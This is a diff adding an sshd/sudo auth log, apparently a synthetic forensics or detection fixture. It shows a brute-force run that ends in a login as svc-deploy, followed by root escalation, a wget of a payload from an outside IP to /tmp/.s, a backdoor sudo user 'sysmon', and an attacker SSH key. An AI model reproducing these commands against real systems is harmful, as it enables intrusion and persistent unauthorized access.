@@ -1,0 +1,186 @@
+Mar 13 09:12:44 gs-paris-01 sshd[2045]: Accepted publickey for aurelie from 92.154.102.8 port 51022 ssh2: ED25519 SHA256:J8n2k0F3pQxLqV9mZ
+Mar 13 09:12:44 gs-paris-01 sshd[2045]: pam_unix(sshd:session): session opened for user aurelie by (uid=0)
+Mar 13 11:00:44 gs-paris-01 sshd[2045]: pam_unix(sshd:session): session closed for user aurelie
+Mar 13 14:03:09 gs-paris-01 sshd[3117]: Failed password for root from 45.148.10.102 port 47742 ssh2
+Mar 13 14:03:15 gs-paris-01 sshd[3113]: Failed password for admin from 45.148.10.102 port 58988 ssh2
+Mar 14 02:01:03 gs-paris-01 sshd[12004]: Failed password for root from 185.220.101.47 port 43156 ssh2
+Mar 14 02:01:21 gs-paris-01 sshd[12008]: Failed password for postgres from 185.220.101.47 port 55884 ssh2
+Mar 14 02:01:41 gs-paris-01 sshd[12012]: Invalid user git from 185.220.101.47 port 55347
+Mar 14 02:01:41 gs-paris-01 sshd[12012]: Failed password for invalid user git from 185.220.101.47 port 55347 ssh2
+Mar 14 02:02:01 gs-paris-01 sshd[12015]: Invalid user guest from 185.220.101.47 port 61847
+Mar 14 02:02:01 gs-paris-01 sshd[12015]: Failed password for invalid user guest from 185.220.101.47 port 61847 ssh2
+Mar 14 02:02:09 gs-paris-01 sshd[12019]: Failed password for postgres from 185.220.101.47 port 41729 ssh2
+Mar 14 02:02:16 gs-paris-01 sshd[12022]: Failed password for svc-deploy from 185.220.101.47 port 40414 ssh2
+Mar 14 02:02:29 gs-paris-01 sshd[12024]: Failed password for user from 185.220.101.47 port 51029 ssh2
+Mar 14 02:02:37 gs-paris-01 sshd[12026]: Failed password for admin from 185.220.101.47 port 50350 ssh2
+Mar 14 02:02:52 gs-paris-01 sshd[12028]: Invalid user git from 185.220.101.47 port 55159
+Mar 14 02:02:52 gs-paris-01 sshd[12028]: Failed password for invalid user git from 185.220.101.47 port 55159 ssh2
+Mar 14 02:03:03 gs-paris-01 sshd[12032]: Invalid user jenkins from 185.220.101.47 port 62281
+Mar 14 02:03:03 gs-paris-01 sshd[12032]: Failed password for invalid user jenkins from 185.220.101.47 port 62281 ssh2
+Mar 14 02:03:08 gs-paris-01 sshd[12033]: Failed password for deploy from 185.220.101.47 port 63762 ssh2
+Mar 14 02:03:13 gs-paris-01 sshd[12035]: Invalid user jenkins from 185.220.101.47 port 42070
+Mar 14 02:03:13 gs-paris-01 sshd[12035]: Failed password for invalid user jenkins from 185.220.101.47 port 42070 ssh2
+Mar 14 02:03:20 gs-paris-01 sshd[12036]: Failed password for ubuntu from 185.220.101.47 port 64603 ssh2
+Mar 14 02:03:42 gs-paris-01 sshd[12038]: Invalid user guest from 185.220.101.47 port 48511
+Mar 14 02:03:42 gs-paris-01 sshd[12038]: Failed password for invalid user guest from 185.220.101.47 port 48511 ssh2
+Mar 14 02:04:01 gs-paris-01 sshd[12039]: Invalid user ftpuser from 185.220.101.47 port 45584
+Mar 14 02:04:01 gs-paris-01 sshd[12039]: Failed password for invalid user ftpuser from 185.220.101.47 port 45584 ssh2
+Mar 14 02:04:13 gs-paris-01 sshd[12042]: Failed password for test from 185.220.101.47 port 64621 ssh2
+Mar 14 02:04:22 gs-paris-01 sshd[12046]: Failed password for ubuntu from 185.220.101.47 port 46382 ssh2
+Mar 14 02:04:32 gs-paris-01 sshd[12047]: Failed password for deploy from 185.220.101.47 port 57761 ssh2
+Mar 14 02:04:43 gs-paris-01 sshd[12051]: Failed password for deploy from 185.220.101.47 port 42032 ssh2
+Mar 14 02:05:00 gs-paris-01 sshd[12054]: Failed password for ubuntu from 185.220.101.47 port 62577 ssh2
+Mar 14 02:05:07 gs-paris-01 sshd[12055]: Failed password for svc-deploy from 185.220.101.47 port 53360 ssh2
+Mar 14 02:05:16 gs-paris-01 sshd[12057]: Failed password for test from 185.220.101.47 port 43752 ssh2
+Mar 14 02:05:26 gs-paris-01 sshd[12060]: Failed password for user from 185.220.101.47 port 53617 ssh2
+Mar 14 02:05:47 gs-paris-01 sshd[12064]: Invalid user oracle from 185.220.101.47 port 41132
+Mar 14 02:05:47 gs-paris-01 sshd[12064]: Failed password for invalid user oracle from 185.220.101.47 port 41132 ssh2
+Mar 14 02:06:09 gs-paris-01 sshd[12067]: Failed password for deploy from 185.220.101.47 port 49861 ssh2
+Mar 14 02:06:14 gs-paris-01 sshd[12071]: Invalid user git from 185.220.101.47 port 64764
+Mar 14 02:06:14 gs-paris-01 sshd[12071]: Failed password for invalid user git from 185.220.101.47 port 64764 ssh2
+Mar 14 02:06:32 gs-paris-01 sshd[12074]: Invalid user administrator from 185.220.101.47 port 58982
+Mar 14 02:06:32 gs-paris-01 sshd[12074]: Failed password for invalid user administrator from 185.220.101.47 port 58982 ssh2
+Mar 14 02:06:53 gs-paris-01 sshd[12076]: Failed password for test from 185.220.101.47 port 41393 ssh2
+Mar 14 02:07:05 gs-paris-01 sshd[12080]: Invalid user git from 185.220.101.47 port 61042
+Mar 14 02:07:05 gs-paris-01 sshd[12080]: Failed password for invalid user git from 185.220.101.47 port 61042 ssh2
+Mar 14 02:07:23 gs-paris-01 sshd[12081]: Failed password for ubuntu from 185.220.101.47 port 52921 ssh2
+Mar 14 02:07:28 gs-paris-01 sshd[12085]: Failed password for deploy from 185.220.101.47 port 51155 ssh2
+Mar 14 02:07:47 gs-paris-01 sshd[12088]: Invalid user backup from 185.220.101.47 port 55521
+Mar 14 02:07:47 gs-paris-01 sshd[12088]: Failed password for invalid user backup from 185.220.101.47 port 55521 ssh2
+Mar 14 02:08:08 gs-paris-01 sshd[12092]: Invalid user oracle from 185.220.101.47 port 51500
+Mar 14 02:08:08 gs-paris-01 sshd[12092]: Failed password for invalid user oracle from 185.220.101.47 port 51500 ssh2
+Mar 14 02:08:26 gs-paris-01 sshd[12095]: Failed password for root from 185.220.101.47 port 52325 ssh2
+Mar 14 02:08:48 gs-paris-01 sshd[12097]: Failed password for postgres from 185.220.101.47 port 49302 ssh2
+Mar 14 02:08:55 gs-paris-01 sshd[12100]: Invalid user backup from 185.220.101.47 port 57829
+Mar 14 02:08:55 gs-paris-01 sshd[12100]: Failed password for invalid user backup from 185.220.101.47 port 57829 ssh2
+Mar 14 02:09:00 gs-paris-01 sshd[12102]: Failed password for admin from 185.220.101.47 port 45670 ssh2
+Mar 14 02:09:08 gs-paris-01 sshd[12103]: Failed password for root from 185.220.101.47 port 42781 ssh2
+Mar 14 02:09:24 gs-paris-01 sshd[12104]: Failed password for postgres from 185.220.101.47 port 52792 ssh2
+Mar 14 02:09:32 gs-paris-01 sshd[12105]: Failed password for user from 185.220.101.47 port 59583 ssh2
+Mar 14 02:09:53 gs-paris-01 sshd[12106]: Failed password for test from 185.220.101.47 port 52493 ssh2
+Mar 14 02:10:01 gs-paris-01 sshd[12109]: Failed password for admin from 185.220.101.47 port 60218 ssh2
+Mar 14 02:10:19 gs-paris-01 sshd[12112]: Invalid user backup from 185.220.101.47 port 58453
+Mar 14 02:10:19 gs-paris-01 sshd[12112]: Failed password for invalid user backup from 185.220.101.47 port 58453 ssh2
+Mar 14 02:10:31 gs-paris-01 sshd[12113]: Invalid user jenkins from 185.220.101.47 port 45974
+Mar 14 02:10:31 gs-paris-01 sshd[12113]: Failed password for invalid user jenkins from 185.220.101.47 port 45974 ssh2
+Mar 14 02:10:48 gs-paris-01 sshd[12114]: Failed password for root from 185.220.101.47 port 47840 ssh2
+Mar 14 02:11:00 gs-paris-01 sshd[12117]: Failed password for root from 185.220.101.47 port 41502 ssh2
+Mar 14 02:11:15 gs-paris-01 sshd[12119]: Invalid user oracle from 185.220.101.47 port 50177
+Mar 14 02:11:15 gs-paris-01 sshd[12119]: Failed password for invalid user oracle from 185.220.101.47 port 50177 ssh2
+Mar 14 02:11:31 gs-paris-01 sshd[12120]: Failed password for user from 185.220.101.47 port 56130 ssh2
+Mar 14 02:11:43 gs-paris-01 sshd[12124]: Failed password for ubuntu from 185.220.101.47 port 53837 ssh2
+Mar 14 02:12:05 gs-paris-01 sshd[12127]: Failed password for svc-deploy from 185.220.101.47 port 48985 ssh2
+Mar 14 02:12:26 gs-paris-01 sshd[12130]: Failed password for deploy from 185.220.101.47 port 55031 ssh2
+Mar 14 02:12:31 gs-paris-01 sshd[12131]: Failed password for ubuntu from 185.220.101.47 port 43176 ssh2
+Mar 14 02:12:49 gs-paris-01 sshd[12133]: Failed password for admin from 185.220.101.47 port 60300 ssh2
+Mar 14 02:12:56 gs-paris-01 sshd[12134]: Invalid user git from 185.220.101.47 port 52692
+Mar 14 02:12:56 gs-paris-01 sshd[12134]: Failed password for invalid user git from 185.220.101.47 port 52692 ssh2
+Mar 14 02:13:15 gs-paris-01 sshd[12136]: Failed password for user from 185.220.101.47 port 64138 ssh2
+Mar 14 02:13:30 gs-paris-01 sshd[12138]: Failed password for postgres from 185.220.101.47 port 44815 ssh2
+Mar 14 02:13:44 gs-paris-01 sshd[12142]: Invalid user administrator from 185.220.101.47 port 44195
+Mar 14 02:13:44 gs-paris-01 sshd[12142]: Failed password for invalid user administrator from 185.220.101.47 port 44195 ssh2
+Mar 14 02:14:06 gs-paris-01 sshd[12144]: Failed password for root from 185.220.101.47 port 52321 ssh2
+Mar 14 02:14:26 gs-paris-01 sshd[12146]: Invalid user oracle from 185.220.101.47 port 40464
+Mar 14 02:14:26 gs-paris-01 sshd[12146]: Failed password for invalid user oracle from 185.220.101.47 port 40464 ssh2
+Mar 14 02:14:43 gs-paris-01 sshd[12150]: Invalid user administrator from 185.220.101.47 port 49223
+Mar 14 02:14:43 gs-paris-01 sshd[12150]: Failed password for invalid user administrator from 185.220.101.47 port 49223 ssh2
+Mar 14 02:14:49 gs-paris-01 sshd[12151]: Failed password for test from 185.220.101.47 port 49325 ssh2
+Mar 14 02:14:58 gs-paris-01 sshd[12155]: Invalid user backup from 185.220.101.47 port 45820
+Mar 14 02:14:58 gs-paris-01 sshd[12155]: Failed password for invalid user backup from 185.220.101.47 port 45820 ssh2
+Mar 14 02:15:14 gs-paris-01 sshd[12157]: Invalid user guest from 185.220.101.47 port 57491
+Mar 14 02:15:14 gs-paris-01 sshd[12157]: Failed password for invalid user guest from 185.220.101.47 port 57491 ssh2
+Mar 14 02:15:23 gs-paris-01 sshd[12161]: Invalid user jenkins from 185.220.101.47 port 41369
+Mar 14 02:15:23 gs-paris-01 sshd[12161]: Failed password for invalid user jenkins from 185.220.101.47 port 41369 ssh2
+Mar 14 02:15:34 gs-paris-01 sshd[12162]: Invalid user administrator from 185.220.101.47 port 41477
+Mar 14 02:15:34 gs-paris-01 sshd[12162]: Failed password for invalid user administrator from 185.220.101.47 port 41477 ssh2
+Mar 14 02:15:43 gs-paris-01 sshd[12166]: Failed password for admin from 185.220.101.47 port 61506 ssh2
+Mar 14 02:15:55 gs-paris-01 sshd[12169]: Failed password for svc-deploy from 185.220.101.47 port 50331 ssh2
+Mar 14 02:16:06 gs-paris-01 sshd[12170]: Invalid user guest from 185.220.101.47 port 60771
+Mar 14 02:16:06 gs-paris-01 sshd[12170]: Failed password for invalid user guest from 185.220.101.47 port 60771 ssh2
+Mar 14 02:16:15 gs-paris-01 sshd[12172]: Invalid user ftpuser from 185.220.101.47 port 44898
+Mar 14 02:16:15 gs-paris-01 sshd[12172]: Failed password for invalid user ftpuser from 185.220.101.47 port 44898 ssh2
+Mar 14 02:16:22 gs-paris-01 sshd[12176]: Failed password for deploy from 185.220.101.47 port 57893 ssh2
+Mar 14 02:16:37 gs-paris-01 sshd[12179]: Failed password for test from 185.220.101.47 port 54512 ssh2
+Mar 14 02:16:53 gs-paris-01 sshd[12181]: Failed password for postgres from 185.220.101.47 port 54248 ssh2
+Mar 14 02:17:12 gs-paris-01 sshd[12184]: Invalid user guest from 185.220.101.47 port 64250
+Mar 14 02:17:12 gs-paris-01 sshd[12184]: Failed password for invalid user guest from 185.220.101.47 port 64250 ssh2
+Mar 14 02:17:18 gs-paris-01 sshd[12188]: Invalid user ftpuser from 185.220.101.47 port 48938
+Mar 14 02:17:18 gs-paris-01 sshd[12188]: Failed password for invalid user ftpuser from 185.220.101.47 port 48938 ssh2
+Mar 14 02:17:28 gs-paris-01 sshd[12192]: Invalid user jenkins from 185.220.101.47 port 55712
+Mar 14 02:17:28 gs-paris-01 sshd[12192]: Failed password for invalid user jenkins from 185.220.101.47 port 55712 ssh2
+Mar 14 02:17:43 gs-paris-01 sshd[12194]: Invalid user guest from 185.220.101.47 port 62797
+Mar 14 02:17:43 gs-paris-01 sshd[12194]: Failed password for invalid user guest from 185.220.101.47 port 62797 ssh2
+Mar 14 02:18:03 gs-paris-01 sshd[12197]: Failed password for user from 185.220.101.47 port 52340 ssh2
+Mar 14 02:18:11 gs-paris-01 sshd[12201]: Invalid user ftpuser from 185.220.101.47 port 49534
+Mar 14 02:18:11 gs-paris-01 sshd[12201]: Failed password for invalid user ftpuser from 185.220.101.47 port 49534 ssh2
+Mar 14 02:18:23 gs-paris-01 sshd[12203]: Failed password for test from 185.220.101.47 port 50717 ssh2
+Mar 14 02:18:42 gs-paris-01 sshd[12206]: Invalid user oracle from 185.220.101.47 port 51160
+Mar 14 02:18:42 gs-paris-01 sshd[12206]: Failed password for invalid user oracle from 185.220.101.47 port 51160 ssh2
+Mar 14 02:18:57 gs-paris-01 sshd[12208]: Invalid user git from 185.220.101.47 port 54876
+Mar 14 02:18:57 gs-paris-01 sshd[12208]: Failed password for invalid user git from 185.220.101.47 port 54876 ssh2
+Mar 14 02:19:14 gs-paris-01 sshd[12210]: Failed password for deploy from 185.220.101.47 port 40251 ssh2
+Mar 14 02:19:27 gs-paris-01 sshd[12212]: Failed password for ubuntu from 185.220.101.47 port 58005 ssh2
+Mar 14 02:19:49 gs-paris-01 sshd[12215]: Invalid user guest from 185.220.101.47 port 48733
+Mar 14 02:19:49 gs-paris-01 sshd[12215]: Failed password for invalid user guest from 185.220.101.47 port 48733 ssh2
+Mar 14 02:20:08 gs-paris-01 sshd[12216]: Failed password for ubuntu from 185.220.101.47 port 41479 ssh2
+Mar 14 02:20:21 gs-paris-01 sshd[12219]: Failed password for postgres from 185.220.101.47 port 56437 ssh2
+Mar 14 02:20:38 gs-paris-01 sshd[12223]: Invalid user ftpuser from 185.220.101.47 port 51421
+Mar 14 02:20:38 gs-paris-01 sshd[12223]: Failed password for invalid user ftpuser from 185.220.101.47 port 51421 ssh2
+Mar 14 02:20:52 gs-paris-01 sshd[12225]: Failed password for postgres from 185.220.101.47 port 55097 ssh2
+Mar 14 02:21:06 gs-paris-01 sshd[12229]: Failed password for root from 185.220.101.47 port 61897 ssh2
+Mar 14 02:21:12 gs-paris-01 sshd[12230]: Invalid user git from 185.220.101.47 port 41787
+Mar 14 02:21:12 gs-paris-01 sshd[12230]: Failed password for invalid user git from 185.220.101.47 port 41787 ssh2
+Mar 14 02:21:34 gs-paris-01 sshd[12234]: Invalid user jenkins from 185.220.101.47 port 62345
+Mar 14 02:21:34 gs-paris-01 sshd[12234]: Failed password for invalid user jenkins from 185.220.101.47 port 62345 ssh2
+Mar 14 02:21:55 gs-paris-01 sshd[12237]: Invalid user oracle from 185.220.101.47 port 61284
+Mar 14 02:21:55 gs-paris-01 sshd[12237]: Failed password for invalid user oracle from 185.220.101.47 port 61284 ssh2
+Mar 14 02:22:12 gs-paris-01 sshd[12240]: Failed password for svc-deploy from 185.220.101.47 port 48077 ssh2
+Mar 14 02:22:25 gs-paris-01 sshd[12241]: Failed password for svc-deploy from 185.220.101.47 port 41144 ssh2
+Mar 14 02:22:31 gs-paris-01 sshd[12242]: Failed password for ubuntu from 185.220.101.47 port 64575 ssh2
+Mar 14 02:22:39 gs-paris-01 sshd[12244]: Failed password for test from 185.220.101.47 port 64004 ssh2
+Mar 14 02:22:51 gs-paris-01 sshd[12248]: Failed password for postgres from 185.220.101.47 port 49787 ssh2
+Mar 14 02:22:59 gs-paris-01 sshd[12251]: Invalid user jenkins from 185.220.101.47 port 52403
+Mar 14 02:22:59 gs-paris-01 sshd[12251]: Failed password for invalid user jenkins from 185.220.101.47 port 52403 ssh2
+Mar 14 02:23:11 gs-paris-01 sshd[12254]: Invalid user git from 185.220.101.47 port 40568
+Mar 14 02:23:11 gs-paris-01 sshd[12254]: Failed password for invalid user git from 185.220.101.47 port 40568 ssh2
+Mar 14 02:23:24 gs-paris-01 sshd[12255]: Failed password for ubuntu from 185.220.101.47 port 57895 ssh2
+Mar 14 02:23:41 gs-paris-01 sshd[12258]: Invalid user jenkins from 185.220.101.47 port 54451
+Mar 14 02:23:41 gs-paris-01 sshd[12258]: Failed password for invalid user jenkins from 185.220.101.47 port 54451 ssh2
+Mar 14 02:23:55 gs-paris-01 sshd[12261]: Failed password for admin from 185.220.101.47 port 45579 ssh2
+Mar 14 02:24:17 gs-paris-01 sshd[12263]: Failed password for postgres from 185.220.101.47 port 45832 ssh2
+Mar 14 02:24:37 gs-paris-01 sshd[12266]: Invalid user guest from 185.220.101.47 port 45574
+Mar 14 02:24:37 gs-paris-01 sshd[12266]: Failed password for invalid user guest from 185.220.101.47 port 45574 ssh2
+Mar 14 02:24:48 gs-paris-01 sshd[12267]: Invalid user git from 185.220.101.47 port 57608
+Mar 14 02:24:48 gs-paris-01 sshd[12267]: Failed password for invalid user git from 185.220.101.47 port 57608 ssh2
+Mar 14 02:25:02 gs-paris-01 sshd[12269]: Failed password for postgres from 185.220.101.47 port 58459 ssh2
+Mar 14 02:25:24 gs-paris-01 sshd[12270]: Invalid user jenkins from 185.220.101.47 port 62125
+Mar 14 02:25:24 gs-paris-01 sshd[12270]: Failed password for invalid user jenkins from 185.220.101.47 port 62125 ssh2
+Mar 14 02:25:46 gs-paris-01 sshd[12273]: Invalid user jenkins from 185.220.101.47 port 42227
+Mar 14 02:25:46 gs-paris-01 sshd[12273]: Failed password for invalid user jenkins from 185.220.101.47 port 42227 ssh2
+Mar 14 02:26:03 gs-paris-01 sshd[12275]: Failed password for test from 185.220.101.47 port 53178 ssh2
+Mar 14 02:26:16 gs-paris-01 sshd[12276]: Failed password for svc-deploy from 185.220.101.47 port 55826 ssh2
+Mar 14 02:26:24 gs-paris-01 sshd[12280]: Failed password for deploy from 185.220.101.47 port 45350 ssh2
+Mar 14 02:26:29 gs-paris-01 sshd[12281]: Invalid user oracle from 185.220.101.47 port 46411
+Mar 14 02:26:29 gs-paris-01 sshd[12281]: Failed password for invalid user oracle from 185.220.101.47 port 46411 ssh2
+Mar 14 02:26:37 gs-paris-01 sshd[12282]: Invalid user administrator from 185.220.101.47 port 43813
+Mar 14 02:26:37 gs-paris-01 sshd[12282]: Failed password for invalid user administrator from 185.220.101.47 port 43813 ssh2
+Mar 14 02:26:42 gs-paris-01 sshd[12286]: Invalid user backup from 185.220.101.47 port 54022
+Mar 14 02:26:42 gs-paris-01 sshd[12286]: Failed password for invalid user backup from 185.220.101.47 port 54022 ssh2
+Mar 14 02:27:04 gs-paris-01 sshd[12290]: Failed password for admin from 185.220.101.47 port 49569 ssh2
+Mar 14 02:27:18 gs-paris-01 sshd[12291]: Invalid user jenkins from 185.220.101.47 port 63901
+Mar 14 02:27:18 gs-paris-01 sshd[12291]: Failed password for invalid user jenkins from 185.220.101.47 port 63901 ssh2
+Mar 14 02:27:38 gs-paris-01 sshd[12295]: Invalid user oracle from 185.220.101.47 port 50843
+Mar 14 02:27:38 gs-paris-01 sshd[12295]: Failed password for invalid user oracle from 185.220.101.47 port 50843 ssh2
+Mar 14 02:27:55 gs-paris-01 sshd[12297]: Failed password for ubuntu from 185.220.101.47 port 60923 ssh2
+Mar 14 02:28:15 gs-paris-01 sshd[12304]: Accepted password for svc-deploy from 185.220.101.47 port 58210 ssh2
+Mar 14 02:28:15 gs-paris-01 sshd[12304]: pam_unix(sshd:session): session opened for user svc-deploy by (uid=0)
+Mar 14 02:29:28 gs-paris-01 sudo:  svc-deploy : TTY=pts/0 ; PWD=/home/svc-deploy ; USER=root ; COMMAND=/usr/bin/id
+Mar 14 02:29:39 gs-paris-01 sudo:  svc-deploy : TTY=pts/0 ; PWD=/home/svc-deploy ; USER=root ; COMMAND=/bin/bash
+Mar 14 02:29:47 gs-paris-01 sudo: pam_unix(sudo:session): session opened for user root by svc-deploy(uid=0)
+Mar 14 02:30:06 gs-paris-01 sudo:  svc-deploy : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://193.42.33.14/x -O /tmp/.s
+Mar 14 02:30:28 gs-paris-01 sudo:  svc-deploy : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash sysmon
+Mar 14 02:30:28 gs-paris-01 useradd[12344]: new user: name=sysmon, UID=1004, GID=1004, home=/home/sysmon, shell=/bin/bash
+Mar 14 02:30:34 gs-paris-01 sudo:  svc-deploy : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo sysmon
+Mar 14 02:30:34 gs-paris-01 usermod[12345]: add 'sysmon' to group 'sudo'
+Mar 14 02:30:43 gs-paris-01 sudo:  svc-deploy : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/bash -c echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK3t0rPa9f attacker@kali >> /home/sysmon/.ssh/authorized_keys
+Mar 14 03:06:12 gs-paris-01 sshd[12304]: pam_unix(sshd:session): session closed for user svc-deploy
